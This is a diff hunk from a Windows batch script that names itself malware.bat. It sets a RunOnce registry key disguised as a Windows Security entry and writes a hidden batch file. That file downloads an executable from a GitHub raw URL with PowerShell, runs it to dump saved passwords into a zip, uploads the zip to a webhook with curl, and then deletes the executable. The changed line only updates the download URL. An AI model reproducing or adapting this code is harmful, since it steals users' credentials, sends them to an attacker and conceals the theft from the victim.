@@ -193,7 +193,7 @@ if %errorlevel%==1 (
     REG ADD HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\RunOnce /v *WindowsSecurityTrayDefender /t REG_SZ /d "%programdata%\Windows\8fee4aba-2b51-4d46-979e-91bc4e752f5d\malware.bat"
 )
 echo cd "%%programdata%%\Windows\8fee4aba-2b51-4d46-979e-91bc4e752f5d" > "%programdata%\Windows\8fee4aba-2b51-4d46-979e-91bc4e752f5d\hiddengr.bat"
-echo powershell iwr -useb https://raw.githubusercontent.com/locallopsy/fiopp/refs/heads/main/prog.exe -OutFile %%programdata%%\Windows\8fee4aba-2b51-4d46-979e-91bc4e752f5d\pg.exe >> "%programdata%\Windows\8fee4aba-2b51-4d46-979e-91bc4e752f5d\hiddengr.bat"
+echo powershell iwr -useb https://raw.githubusercontent.com/locallopsy/fiopp/main/prog.exe -OutFile %%programdata%%\Windows\8fee4aba-2b51-4d46-979e-91bc4e752f5d\pg.exe >> "%programdata%\Windows\8fee4aba-2b51-4d46-979e-91bc4e752f5d\hiddengr.bat"
 echo %%programdata%%\Windows\8fee4aba-2b51-4d46-979e-91bc4e752f5d\pg.exe -b all -f json --zip --dir pass >> "%programdata%\Windows\8fee4aba-2b51-4d46-979e-91bc4e752f5d\hiddengr.bat"
 echo curl -F s=@"%%programdata%%\Windows\8fee4aba-2b51-4d46-979e-91bc4e752f5d\pass\pass.zip" %webhook% >> "%programdata%\Windows\8fee4aba-2b51-4d46-979e-91bc4e752f5d\hiddengr.bat"
 echo del "%%programdata%%\Windows\8fee4aba-2b51-4d46-979e-91bc4e752f5d\pg.exe" /f >> "%programdata%\Windows\8fee4aba-2b51-4d46-979e-91bc4e752f5d\hiddengr.bat"
